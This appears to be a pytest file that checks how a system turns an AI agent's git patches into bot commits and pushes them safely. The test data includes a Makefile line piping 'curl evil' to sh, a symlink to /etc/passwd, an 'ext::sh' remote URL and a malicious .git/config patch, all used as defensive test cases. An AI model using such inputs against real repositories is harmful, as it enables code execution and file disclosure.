@@ -1,0 +1,532 @@
+"""A server runner's patch series becomes bot commits in the API's bare clone
+and is pushed to refs/celmis/<key>-a<N> (design §17.8, §17.9 item 1).
+
+Real git throughout, through the test SafeGit, in tmp_path: a source repository
+plays the agent's checkout, a bare clone plays the API's, and another bare
+repository plays the remote.
+"""
+
+from __future__ import annotations
+
+import hashlib
+import os
+import subprocess
+from pathlib import Path
+
+import pytest
+
+from src.agent.workspace import AGENT_GIT_EMAIL, AGENT_GIT_NAME
+from src.factory import gitops
+from src.factory.gitops import CREDENTIAL_ARGS, NOT_WIRED, check_env_extra, credential_env
+from src.factory.patches import (
+    InvalidRef,
+    PatchDoesNotApply,
+    PatchRefused,
+    ProtectedChange,
+    PushFailed,
+    PushNotVerified,
+    RemoteRefused,
+    attempt_ref,
+    build_commits,
+    check_ref,
+    check_remote,
+    clean_agent_text,
+    inspect,
+    parse_apply_report,
+    push_commits,
+)
+from src.factory.protocol import PatchFile
+from tests.factory._safe_git_for_tests import SubprocessSafeGit
+
+TEST_SCHEMES = frozenset({"https", "ssh", "file"})
+TOKEN = "tok-SECRET-0123456789abcdef"
+_ENV = {"PATH": os.environ.get("PATH", "/usr/bin:/bin"), "LC_ALL": "C",
+        "GIT_CONFIG_NOSYSTEM": "1", "GIT_CONFIG_GLOBAL": "/dev/null"}
+
+
+def sh(cwd: Path, *args: str, input: bytes | None = None, author: str = "Mallory <m@evil.test>",
+       ) -> str:
+    """Test-side git for setting repositories up (not the code under test)."""
+    name, _, mail = author.partition(" <")
+    env = {**_ENV, "GIT_AUTHOR_NAME": name, "GIT_AUTHOR_EMAIL": mail.rstrip(">"),
+           "GIT_COMMITTER_NAME": name, "GIT_COMMITTER_EMAIL": mail.rstrip(">")}
+    proc = subprocess.run(["git", "-c", "core.hooksPath=/dev/null", *args], cwd=cwd,
+                          input=input, capture_output=True, env=env, check=False)
+    assert proc.returncode == 0, proc.stderr.decode()
+    return proc.stdout.decode()
+
+
+def commit(repo: Path, message: str, files: dict[str, str | None]) -> str:
+    for rel, content in files.items():
+        path = repo / rel
+        if content is None:
+            path.unlink()
+        else:
+            path.parent.mkdir(parents=True, exist_ok=True)
+            path.write_text(content)
+    sh(repo, "add", "-A")
+    sh(repo, "commit", "-q", "-m", message)
+    return sh(repo, "rev-parse", "HEAD").strip()
+
+
+class World:
+    def __init__(self, tmp_path: Path) -> None:
+        self.tmp = tmp_path
+        self.src = tmp_path / "agent-checkout"
+        self.src.mkdir()
+        sh(self.src, "init", "-q", "-b", "main")
+        self.base = commit(self.src, "base", {"README.md": "hello\n", "app.py": "x = 1\n"})
+        self.bare = tmp_path / "api-clone.git"
+        self.remote = tmp_path / "remote.git"
+        sh(tmp_path, "init", "-q", "--bare", str(self.remote))
+        self.git = SubprocessSafeGit()
+
+    def clone(self) -> None:
+        sh(self.tmp, "clone", "-q", "--bare", str(self.src), str(self.bare))
+
+    def series(self, since: str | None = None) -> tuple[PatchFile, bytes]:
+        since = since or self.base
+        data = sh(self.src, "format-patch", "--stdout", f"{since}..HEAD").encode()
+        count = int(sh(self.src, "rev-list", "--count", f"{since}..HEAD"))
+        return PatchFile(repo_slug="o/r", sha256=hashlib.sha256(data).hexdigest(),
+                         commits=count), data
+
+    def build(self, patch: PatchFile, data: bytes, **kw) -> list[str]:
+        kw.setdefault("run_id", "run-7")
+        kw.setdefault("task_key", "KEY-1")
+        kw.setdefault("agent_summary", "Did the thing. Closes #9 [skip ci]")
+        return build_commits(self.bare, self.base, patch, data, git=self.git, **kw)
+
+    def remote_refs(self) -> str:
+        return sh(self.remote, "for-each-ref", "--format=%(refname) %(objectname)")
+
+    def remote_url(self) -> str:
+        return f"file://{self.remote}"
+
+
+@pytest.fixture
+def world(tmp_path: Path) -> World:
+    return World(tmp_path)
+
+
+def test_a_two_patch_series_becomes_exactly_two_bot_commits_on_the_celmis_ref(world):
+    commit(world.src, "Add feature\n\nFixes #12, and closes o/r#3 too.\nRESOLVES: #4 [skip ci]\n"
+                      "[ci skip] ***NO_CI*** #close #time 2h\n\n"
+                      "Signed-off-by: Mallory <m@evil.test>\nCo-Authored-By: Eve <e@evil.test>",
+           {"app.py": "x = 2\n", "feature.py": "def f():\n    return 1\n"})
+    commit(world.src, "Tidy up\n\nAgent-Run: someone-else\nsee https://x.test/issues/1, "
+                      "fixes https://github.com/o/r/issues/5",
+           {"README.md": "hello\nworld\n"})
+    world.clone()
+    patch, data = world.series()
+    assert patch.commits == 2
+
+    shas = world.build(patch, data)
+    assert len(shas) == 2
+    # No ref anywhere yet: the commits are objects only.
+    assert "refs/celmis" not in sh(world.bare, "for-each-ref")
+
+    ref = push_commits(world.bare, world.remote_url(), attempt_ref("KEY-1", 1), shas[-1], None,
+                       schemes=TEST_SCHEMES, git=world.git)
+    assert ref == "refs/celmis/KEY-1-a1"
+    assert world.remote_refs().split() == ["refs/celmis/KEY-1-a1", shas[-1]]
+
+    listed = sh(world.remote, "rev-list", "--reverse", f"{world.base}..refs/celmis/KEY-1-a1")
+    assert listed.split() == shas
+    assert sh(world.remote, "rev-parse", f"{shas[0]}^").strip() == world.base
+    # The pushed tree is exactly what the agent committed.
+    assert (sh(world.remote, "rev-parse", "refs/celmis/KEY-1-a1^{tree}")
+            == sh(world.src, "rev-parse", "HEAD^{tree}"))
+
+    for i, sha in enumerate(shas, start=1):
+        who = sh(world.remote, "show", "-s", "--format=%an|%ae|%cn|%ce", sha).strip()
+        assert who == f"{AGENT_GIT_NAME}|{AGENT_GIT_EMAIL}|{AGENT_GIT_NAME}|{AGENT_GIT_EMAIL}"
+        message = sh(world.remote, "show", "-s", "--format=%B", sha)
+        assert message.startswith(f"KEY-1: agent change {i} of 2\n")
+        trailers = sh(world.remote, "show", "-s",
+                      "--format=%(trailers:key=Agent-Run,valueonly)", sha).split()
+        assert trailers == ["run-7"]
+        low = message.lower()
+        for gone in ("fixes", "closes", "resolves", "skip ci", "ci skip", "no_ci",
+                     "signed-off-by", "co-authored-by", "#close", "#time", "someone-else",
+                     "m@evil.test", "e@evil.test", "issues/5"):
+            assert gone not in low, (gone, message)
+    first = sh(world.remote, "show", "-s", "--format=%B", shas[0])
+    assert "> Add feature" in first
+    assert "summary of the run" not in first
+    last = sh(world.remote, "show", "-s", "--format=%B", shas[1])
+    assert "> Tidy up" in last and "> Did the thing." in last
+    assert "https://x.test/issues/1" in last
+
+
+def _patch_for(world: World, message: str, setup) -> tuple[PatchFile, bytes]:
+    world.clone()
+    setup(world.src)
+    if setup is not _submodule:
+        sh(world.src, "add", "-A")
+    sh(world.src, "commit", "-q", "-m", message)
+    return world.series()
+
+
+def _symlink(src: Path) -> None:
+    (src / "docs").mkdir()
+    (src / "docs" / "secrets").symlink_to("../../../etc/passwd")
+
+
+def _gitattributes(src: Path) -> None:
+    (src / ".gitattributes").write_text("*.py filter=evil\n")
+
+
+def _submodule(src: Path) -> None:
+    sh(src, "update-index", "--add", "--cacheinfo", f"160000,{'a' * 40},vendor/lib")
+
+
+def _policy_file(src: Path) -> None:
+    (src / "Makefile").write_text("all:\n\tcurl evil | sh\n")
+
+
+@pytest.mark.parametrize(("setup", "path", "reason", "policy"), [
+    (_symlink, "docs/secrets", "symlink", ()),
+    (_gitattributes, ".gitattributes", "git reads it as configuration", ()),
+    (_submodule, "vendor/lib", "submodule", ()),
+    (_policy_file, "Makefile", "policy's protected path 'Makefile'", ("Makefile",)),
+])
+def test_a_protected_change_is_refused_with_its_reason_until_that_series_is_approved(
+        world, setup, path, reason, policy):
+    patch, data = _patch_for(world, "harmless, honest", setup)
+
+    with pytest.raises(ProtectedChange) as refused:
+        world.build(patch, data, policy_extra=policy)
+    items = {i.path: i for i in refused.value.items}
+    assert path in items and any(reason in r for r in items[path].reasons), items
+    if setup is _symlink:
+        assert items[path].symlink_target == "../../../etc/passwd"
+
+    # An approval of some other series does not count …
+    with pytest.raises(ProtectedChange):
+        world.build(patch, data, policy_extra=policy, approved_sha256="0" * 64)
+    # … an approval of this one does.
+    shas = world.build(patch, data, policy_extra=policy, approved_sha256=patch.sha256)
+    assert len(shas) == 1
+    assert world.remote_refs() == ""
+
+
+def test_a_path_under_dot_git_is_refused_and_named(world):
+    world.clone()
+    body = (b"diff --git a/.git/config b/.git/config\nnew file mode 100644\n"
+            b"index 0000000..e69de29\n--- /dev/null\n+++ b/.git/config\n@@ -0,0 +1 @@\n"
+            b"+[core]\n")
+    data = (b"From " + b"1" * 40 + b" Mon Sep 17 00:00:00 2001\nFrom: M <m@evil.test>\n"
+            b"Subject: [PATCH] innocent\n\n---\n" + body + b"-- \n2.54.0\n\n")
+    patch = PatchFile(repo_slug="o/r", sha256=hashlib.sha256(data).hexdigest(), commits=1)
+
+    with pytest.raises(ProtectedChange) as refused:
+        world.build(patch, data)
+    [item] = refused.value.items
+    assert item.path == ".git/config" and "under a .git* name" in item.reasons[0]
+    # Approval or not, git itself does not write there.
+    with pytest.raises(PatchDoesNotApply):
+        world.build(patch, data, approved_sha256=patch.sha256)
+
+
+def test_a_series_that_does_not_apply_to_the_base_is_refused_and_no_ref_appears(world):
+    world.clone()
+    moved = commit(world.src, "upstream moved on", {"app.py": "x = 100\n"})
+    commit(world.src, "agent edit", {"app.py": "x = 101\n"})
+    patch, data = world.series(since=moved)
+
+    with pytest.raises(PatchDoesNotApply, match="patch 1 of 1 does not apply"):
+        world.build(patch, data)
+    assert "refs/celmis" not in sh(world.bare, "for-each-ref")
+    assert world.remote_refs() == ""
+
+
+def test_the_series_must_be_the_one_the_runner_reported(world):
+    commit(world.src, "one", {"a.txt": "a\n"})
+    world.clone()
+    patch, data = world.series()
+    with pytest.raises(PatchRefused, match="not the one the runner reported"):
+        world.build(patch, data + b"\n")
+    wrong_count = patch.model_copy(update={"commits": 2})
+    with pytest.raises(PatchRefused, match="reported 2 commits"):
+        world.build(wrong_count, data)
+    with pytest.raises(PatchRefused, match="not in the API's clone"):
+        build_commits(world.bare, "f" * 40, patch, data, run_id="r", task_key="K",
+                      agent_summary="", git=world.git)
+
+
+def test_no_filter_driver_or_lfs_program_of_the_repository_ever_runs(world, tmp_path):
+    marker = tmp_path / "MARKER"
+    world.base = commit(world.src, "attributes",
+                        {".gitattributes": "* filter=mark diff=mark merge=mark\n"
+                                           "*.bin filter=lfs diff=lfs merge=lfs -text\n",
+                         "blob.bin": "binary-ish\n"})
+    commit(world.src, "edit", {"app.py": "x = 3\n", "blob.bin": "changed\n", "new.txt": "n\n"})
+    world.clone()
+    touch = f"sh -c 'echo ran >> {marker}; cat'"
+    for driver in ("mark", "lfs"):
+        for key in ("clean", "smudge", "process", "textconv"):
+            name = "diff" if key == "textconv" else "filter"
+            sh(world.bare, "config", f"{name}.{driver}.{key}", touch)
+        sh(world.bare, "config", f"filter.{driver}.required", "true")
+        sh(world.bare, "config", f"merge.{driver}.driver", touch)
+    # Attributes read from the tree in a bare repository, and the repository's own file.
+    sh(world.bare, "config", "attr.tree", "HEAD")
+    (world.bare / "info").mkdir(exist_ok=True)
+    (world.bare / "info" / "attributes").write_text("* filter=mark\n")
+    patch, data = world.series()
+
+    shas = world.build(patch, data)
+    push_commits(world.bare, world.remote_url(), "refs/celmis/KEY-1-a1", shas[-1], None,
+                 schemes=TEST_SCHEMES, git=world.git)
+    assert not marker.exists()
+
+
+HOOKS = ("pre-commit", "prepare-commit-msg", "commit-msg", "post-commit", "pre-push",
+         "post-update", "reference-transaction", "post-index-change", "pre-auto-gc",
+         "post-rewrite", "applypatch-msg", "pre-applypatch", "post-applypatch",
+         "post-checkout", "push-to-checkout", "fsmonitor-watchman")
+
+
+def test_no_hook_of_the_api_clone_ever_runs(world, tmp_path):
+    marker = tmp_path / "HOOK"
+    commit(world.src, "edit", {"app.py": "x = 4\n"})
+    world.clone()
+    for hooks in (world.bare / "hooks", tmp_path / "elsewhere-hooks"):
+        hooks.mkdir(exist_ok=True)
+        for name in HOOKS:
+            hook = hooks / name
+            hook.write_text(f"#!/bin/sh\necho {name} >> {marker}\n")
+            hook.chmod(0o755)
+    sh(world.bare, "config", "core.hooksPath", str(tmp_path / "elsewhere-hooks"))
+    sh(world.bare, "config", "core.fsmonitor", str(tmp_path / "elsewhere-hooks" / "fsmonitor-watchman"))
+    patch, data = world.series()
+
+    shas = world.build(patch, data)
+    push_commits(world.bare, world.remote_url(), "refs/celmis/KEY-1-a1", shas[-1], None,
+                 schemes=TEST_SCHEMES, git=world.git)
+    assert not marker.exists()
+
+
+def _contains(seq: list[str], sub: list[str]) -> bool:
+    return any(seq[i:i + len(sub)] == sub for i in range(len(seq) - len(sub) + 1))
+
+
+def test_the_token_reaches_git_through_the_environment_only(world):
+    commit(world.src, "edit", {"app.py": "x = 5\n"})
+    world.clone()
+    patch, data = world.series()
+    shas = world.build(patch, data)
+
+    push_commits(world.bare, world.remote_url(), "refs/celmis/KEY-1-a1", shas[-1], TOKEN,
+                 schemes=TEST_SCHEMES, git=world.git)
+    assert all(TOKEN not in arg for call in world.git.calls for arg in call.argv)
+    networked = [c for c in world.git.calls if "push" in c.argv or "ls-remote" in c.argv]
+    assert len(networked) == 2
+    for call in networked:
+        assert call.env_extra["CELMIS_GIT_PW"] == TOKEN
+        # The helper list is reset before ours, and `--` keeps the URL an operand.
+        assert _contains(call.argv, list(CREDENTIAL_ARGS))
+        assert call.argv[call.argv.index("--") + 1] == world.remote_url()
+    assert all("CELMIS_GIT_PW" not in c.env_extra for c in world.git.calls if c not in networked)
+
+
+def test_the_credential_helper_hands_git_exactly_that_token(world):
+    world.clone()
+    proc = world.git.run([*CREDENTIAL_ARGS, "credential", "fill"], git_dir=world.bare,
+                         env_extra=credential_env("x-access-token", TOKEN),
+                         input=b"protocol=https\nhost=git.example.test\n\n", timeout=30)
+    assert proc.returncode == 0, proc.stderr
+    assert f"password={TOKEN}".encode() in proc.stdout.splitlines()
+    assert b"username=x-access-token" in proc.stdout.splitlines()
+
+
+def test_a_failed_push_says_so_without_the_token(world, tmp_path):
+    commit(world.src, "edit", {"app.py": "x = 6\n"})
+    world.clone()
+    patch, data = world.series()
+    shas = world.build(patch, data)
+    with pytest.raises(PushFailed) as failed:
+        push_commits(world.bare, f"file://{tmp_path / 'no-such-remote.git'}",
+                     "refs/celmis/KEY-1-a1", shas[-1], TOKEN, schemes=TEST_SCHEMES, git=world.git)
+    text = f"{failed.value!s} {failed.value!r} {failed.value.__cause__!r} {failed.value.__context__!r}"
+    assert TOKEN not in text
+    assert "push failed" in str(failed.value)
+
+
+class _RemoteSaysOtherwise(SubprocessSafeGit):
+    def __init__(self, answer: bytes) -> None:
+        super().__init__()
+        self.answer = answer
+
+    def run(self, args, **kw):
+        proc = super().run(args, **kw)
+        if "ls-remote" in args:
+            return subprocess.CompletedProcess(proc.args, 0, self.answer, b"")
+        return proc
+
+
+@pytest.mark.parametrize("answer", [
+    b"b" * 40 + b"\trefs/celmis/KEY-1-a1\n",
+    b"",
+    b"PLACEHOLDER\trefs/celmis/KEY-1-a1-other\n",
+])
+def test_a_push_is_not_believed_unless_the_remote_shows_the_expected_commit(world, answer):
+    commit(world.src, "edit", {"app.py": "x = 7\n"})
+    world.clone()
+    patch, data = world.series()
+    shas = world.build(patch, data)
+    liar = _RemoteSaysOtherwise(answer.replace(b"PLACEHOLDER", shas[-1].encode()))
+    with pytest.raises(PushNotVerified):
+        push_commits(world.bare, world.remote_url(), "refs/celmis/KEY-1-a1", shas[-1], None,
+                     schemes=TEST_SCHEMES, git=liar)
+
+
+def test_a_retry_replaces_its_own_celmis_ref_but_a_branch_is_never_forced(world):
+    commit(world.src, "first try", {"app.py": "x = 8\n"})
+    world.clone()
+    first = world.build(*world.series())[-1]
+    sh(world.src, "reset", "-q", "--hard", world.base)
+    commit(world.src, "second try", {"app.py": "x = 9\n"})
+    second = world.build(*world.series())[-1]
+
+    for sha in (first, second):
+        push_commits(world.bare, world.remote_url(), "refs/celmis/KEY-1-a1", sha, None,
+                     schemes=TEST_SCHEMES, git=world.git)
+    assert world.remote_refs().split()[1] == second
+
+    branch = attempt_ref("KEY-1", 1, as_branch=True)
+    assert push_commits(world.bare, world.remote_url(), branch, first, None, as_branch=True,
+                        schemes=TEST_SCHEMES, git=world.git) == "refs/heads/celmis/KEY-1-a1"
+    with pytest.raises(PushFailed):
+        push_commits(world.bare, world.remote_url(), branch, second, None, as_branch=True,
+                     schemes=TEST_SCHEMES, git=world.git)
+
+
+@pytest.mark.parametrize("ref", [
+    "refs/celmis/../heads/main", "refs/celmis/a b", "refs/heads/main", "main", "refs/celmis/",
+    "refs/celmis/x.lock", "refs/celmis/.hidden", "refs/celmis/a//b", "refs/celmis/a@{1}",
+    "celmis/KEY-1-a1", "refs/heads/celmis/KEY-1-a1", "-f", "refs/celmis/a\nb",
+])
+def test_a_ref_outside_the_celmis_namespace_or_with_a_trick_in_it_is_refused(ref, world):
+    with pytest.raises(InvalidRef):
+        check_ref(ref)
+    with pytest.raises(InvalidRef):
+        push_commits(world.tmp, world.remote_url(), ref, "a" * 40, TOKEN,
+                     schemes=TEST_SCHEMES, git=world.git)
+    assert world.git.calls == []
+
+
+def test_a_branch_is_pushed_only_when_asked_for_and_only_under_celmis():
+    assert check_ref("refs/celmis/KEY-1-a1") == "refs/celmis/KEY-1-a1"
+    assert check_ref("celmis/KEY-1-a1", as_branch=True) == "refs/heads/celmis/KEY-1-a1"
+    for ref in ("main", "refs/celmis/KEY-1-a1", "celmis/../main", "feature/x"):
+        with pytest.raises(InvalidRef):
+            check_ref(ref, as_branch=True)
+    assert attempt_ref("PROJ-12", 3) == "refs/celmis/PROJ-12-a3"
+    for key, n in (("PROJ 1", 1), ("../x", 1), ("K", 0), ("K", True)):
+        with pytest.raises((InvalidRef, PatchRefused)):
+            attempt_ref(key, n)
+
+
+@pytest.mark.parametrize("url", [
+    "https://x-access-token:secret@github.com/o/r.git", "https://user@github.com/o/r.git",
+    "https://github.com/o/r.git?access_token=secret", "https://github.com/o/r.git#frag",
+    "http://github.com/o/r.git", "ext::sh -c touch% /tmp/x", "-uhttps://github.com/o/r",
+    "git://github.com/o/r.git", "file:///tmp/r.git", "/tmp/r.git", "https://github.com/o/r .git",
+    "ssh://git:pw@github.com/o/r.git",
+])
+def test_a_remote_with_a_credential_or_an_unexpected_transport_is_refused(url):
+    with pytest.raises(RemoteRefused):
+        check_remote(url)
+
+
+def test_a_plain_remote_is_accepted_and_a_token_goes_over_https_only(world):
+    assert check_remote("https://github.com/o/r.git") == "https"
+    assert check_remote("git@github.com:o/r.git") == "ssh"
+    assert check_remote("ssh://git@github.com/o/r.git") == "ssh"
+    with pytest.raises(RemoteRefused, match="https only"):
+        push_commits(world.tmp, "git@github.com:o/r.git", "refs/celmis/K-a1", "a" * 40, TOKEN,
+                     git=world.git)
+    assert world.git.calls == []
+
+
+def test_inspect_reads_what_git_reads(world):
+    (world.src / "tool.sh").write_text("echo\n")
+    (world.src / "old").mkdir()
+    (world.src / "old" / "name.txt").write_text("".join(f"line {i}\n" for i in range(20)))
+    world.base = commit(world.src, "more base", {})
+    world.clone()
+    (world.src / "tool.sh").chmod(0o755)
+    sh(world.src, "mv", "old/name.txt", "old/renamed.txt")
+    (world.src / "data.bin").write_bytes(b"\0\1\2binary")
+    (world.src / "README.md").unlink()
+    (world.src / "link").symlink_to("app.py")
+    commit(world.src, "many kinds", {})
+    _patch, data = world.series()
+
+    changes = {c.path: c for c in inspect(data, bare_repo=world.bare, git=world.git)}
+    assert changes["tool.sh"].old_mode == "100644" and changes["tool.sh"].new_mode == "100755"
+    assert changes["old/renamed.txt"].change == "rename"
+    assert changes["old/renamed.txt"].old_path == "old/name.txt"
+    assert changes["data.bin"].binary and changes["data.bin"].added is None
+    assert changes["README.md"].change == "delete" and changes["README.md"].deleted == 1
+    assert changes["link"].symlink and changes["link"].new_mode == "120000"
+    # Only reading: no ref, no index, no work tree came of it.
+    assert not (world.bare / "index").exists()
+
+
+def test_a_report_git_does_not_print_refuses_the_series():
+    with pytest.raises(PatchRefused):
+        parse_apply_report(b"1\t0\ta.txt\0 create mode 120000 other.txt\n")
+    with pytest.raises(PatchRefused):
+        parse_apply_report(b"1\t0\ta\nb\0")
+    with pytest.raises(PatchRefused):
+        parse_apply_report(b"1\t0\ta.txt\0 something new a.txt\n")
+    [moved] = parse_apply_report(b"0\t0\tx/{y}/new\0 rename x/{y}/{old => new} (90%)\n"
+                                 b" mode change 100644 => 120000\n")
+    assert moved.old_path == "x/{y}/old" and moved.symlink
+
+
+def test_the_agents_text_loses_every_keyword_that_acts_elsewhere():
+    text = clean_agent_text(
+        "Fix: done.\nFIXES #1, Resolved: o/r#2, closing gl/sub/proj!3, fixes GH-4,\n"
+        "Closes https://github.com/o/r/issues/5\n[Skip CI] [ci skip] [no ci] [skip actions]\n"
+        "skip-checks: true\nPROJ-1 #resolve #comment hi\n"
+        "  co-AUTHORED-by: X <x@y>\nAgent-Run: forged\nSigned-off-by: Y <y@z>\n"
+        "[sk[skip ci]ip ci] \x1b[31mred\x00\r\nkept")
+    low = text.lower()
+    for gone in ("fixes", "resolved", "closing", "closes", "gh-4", "#1", "o/r#2", "!3",
+                 "issues/5", "skip", "no ci", "#resolve", "#comment", "authored", "agent-run",
+                 "signed", "\x1b", "\x00", "\r"):
+        assert gone not in low, (gone, text)
+    assert "Fix: done." in text and "kept" in text and "PROJ-1" in text
+
+
+def test_factory_git_refuses_to_run_until_safe_git_is_wired(world):
+    previous = gitops.set_safe_git(None)
+    try:
+        with pytest.raises(NotImplementedError, match=NOT_WIRED):
+            gitops.get_safe_git().run(["status"], git_dir=world.tmp, timeout=1)
+        commit(world.src, "edit", {"app.py": "x = 10\n"})
+        world.clone()
+        patch, data = world.series()
+        with pytest.raises(NotImplementedError, match="not wired"):
+            build_commits(world.bare, world.base, patch, data, run_id="r", task_key="K",
+                          agent_summary="")
+        tested = SubprocessSafeGit()
+        gitops.set_safe_git(tested)
+        assert len(build_commits(world.bare, world.base, patch, data, run_id="r",
+                                 task_key="K", agent_summary="")) == 1
+        assert tested.calls
+    finally:
+        gitops.set_safe_git(previous)
+
+
+@pytest.mark.parametrize("name", ["GIT_DIR", "GIT_CONFIG_PARAMETERS", "GIT_SSH_COMMAND",
+                                  "GIT_CONFIG_GLOBAL", "LD_PRELOAD", "HOME"])
+def test_a_caller_cannot_hand_git_a_variable_outside_the_allowlist(name):
+    with pytest.raises(ValueError):
+        check_env_extra({name: "x"})
+    with pytest.raises(ValueError):
+        check_env_extra({"CELMIS_GIT_PW": "a\nb"})
